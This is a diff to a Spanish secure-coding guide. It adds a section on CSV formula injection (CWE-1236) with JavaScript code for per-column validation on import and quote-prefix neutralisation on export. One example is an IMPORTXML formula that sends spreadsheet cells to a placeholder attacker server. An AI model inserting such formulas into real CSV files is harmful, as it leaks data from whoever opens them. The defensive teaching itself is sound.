@@ -1089,6 +1089,77 @@ Así desaparecen las etiquetas peligrosas como `<script>` que vengan de fuera (s
 
 Ejemplo con `sanitize-html` en la sección [Usar librerías de validación](#usar-librerías-de-validación).
 
+## Validar CSV
+
+En teoría, el formato **CSV** (*comma separated values*) es simple: cada línea es un registro y los campos van separados por comas. La primera línea suele ser la **cabecera** con los nombres de los campos. **Inclúyela siempre**: hace el CSV más extensible y mucho más fácil de manejar con otras herramientas.
+
+En la práctica hay **mucha variación** entre formatos CSV. Pero para la seguridad el problema mayor es otro.
+
+### Inyección de CSV (fórmulas)
+
+Algunas herramientas, como **Microsoft Excel** y **LibreOffice**, **ejecutan** ciertas construcciones al leer un CSV, aunque parezca un formato solo de datos.
+
+- Un campo que empieza por **`=`** se interpreta como "ejecuta estas funciones", y esas funciones **pueden acceder a datos externos**.
+- En algunas hojas de cálculo, un campo como este **envía datos de la hoja a un sitio externo**:
+
+```
+=IMPORTXML(CONCAT("http://servidor-del-atacante?v=", CONCATENATE(A2:E2)), "//a")
+```
+
+Los valores especialmente problemáticos son los que empiezan por **`=`**, **`+`**, **`-`** y **`@`** (y también por tabulador o retorno de carro).
+
+### Cómo protegerse
+
+Al **leer** CSV de una fuente no confiable:
+
+1. Asegúrate de que **cada celda** cumple el **formato esperado** para su columna.
+2. **No pases** datos que no superen la validación.
+3. Ten especial cuidado con las celdas que empiezan por `=`, e **intenta no pasarlas** a otros sistemas, porque algunas herramientas ejecutarían su contenido.
+
+> La solución, como siempre: **validar cada campo antes de aceptarlo**.
+
+#### Valida por tipo, no solo por el primer carácter
+
+| Valor | ¿Empieza por carácter peligroso? | ¿Es legítimo? |
+| --- | --- | --- |
+| `=IMPORTXML(...)` | Sí | ❌ Nunca en un campo de datos |
+| `+57 300 123 4567` | Sí | ✅ En una columna de **teléfono** |
+| `-5` | Sí | ✅ En una columna **numérica** |
+| `@SUM(A1)` | Sí | ❌ |
+| `Santiago` | No | ✅ En una columna de **nombre** |
+
+Por eso, lo correcto es validar **cada columna con su allowlist** (el teléfono con un patrón de teléfono, el número como número) y no solo mirar el primer carácter.
+
+```js
+// Lectura: cada columna con su propia validación
+const columnas = {
+  nombre:   (v) => /^[\p{L} '-]{1,100}$/u.test(v),
+  telefono: (v) => /^\+?[0-9 ]{7,20}$/.test(v),
+  monto:    (v) => /^-?(0|[1-9][0-9]{0,11})(\.[0-9]{1,2})?$/.test(v),
+};
+const filaValida = (fila) => Object.entries(columnas).every(([col, ok]) => typeof fila[col] === 'string' && ok(fila[col]));
+```
+
+#### Y al exportar CSV
+
+Si **tu aplicación genera** un CSV que alguien abrirá en Excel (un reporte, una exportación de datos), los valores que vinieron de usuarios pueden llevar fórmulas. La recomendación de OWASP es **neutralizarlas** anteponiendo una comilla simple y entrecomillando el campo (probado):
+
+```js
+const PELIGROSOS = /^[=+\-@\t\r]/;
+
+function celdaCsv(valor) {
+  let s = String(valor ?? '');
+  if (PELIGROSOS.test(s)) s = `'${s}`;              // Excel la muestra como texto, no la ejecuta
+  return `"${s.replace(/"/g, '""')}"`;              // entrecomillar y escapar comillas
+}
+
+celdaCsv('=1+1');          // "'=1+1"
+celdaCsv('Santiago');      // "Santiago"
+celdaCsv('con "comillas"');// "con ""comillas"""
+```
+
+> 🗒️ Esta vulnerabilidad está catalogada como **CWE-1236** (*Improper Neutralization of Formula Elements in a CSV File*).
+
 ## Validar formatos de datos: JSON
 
 ### Por qué JSON es seguro por defecto
@@ -1171,3 +1242,4 @@ app.post('/cotizaciones', express.json({ limit: '10kb' }), (req, res) => {
 - **Evitar ReDoS**: reescribir el patrón sin cuantificadores anidados, **limitar la longitud** antes, motor DFA (`re2`), **timeout** (en Node, con `vm`) y no ejecutar regex de atacantes. ReDoS solo es real si procesa **entrada no confiable**.
 - **Deserialización insegura**: lo más seguro es no aceptar objetos serializados de fuentes no confiables. Si hace falta: **formatos sin ejecución de código** (JSON) + **autenticar antes de deserializar** (firma, HMAC) + **validar**. Cuidado con la **prototype pollution** en JavaScript. **CWE-502**.
 - **XML**: verifica como mínimo que esté **bien formado**, y si puedes, que sea **válido** según un esquema que **elijas tú**. Desactiva las **entidades externas (XXE)**, que permiten leer archivos y hacer SSRF, y compruébalo en los tests. JSON no tiene este problema. **CWE-611**.
+- **CSV**: Excel y LibreOffice **ejecutan** las celdas que empiezan por `=`, `+`, `-` o `@` (inyección de fórmulas). Valida **cada columna según su tipo** al leer, y **neutraliza** (prefijo `'`) al exportar. **CWE-1236**.
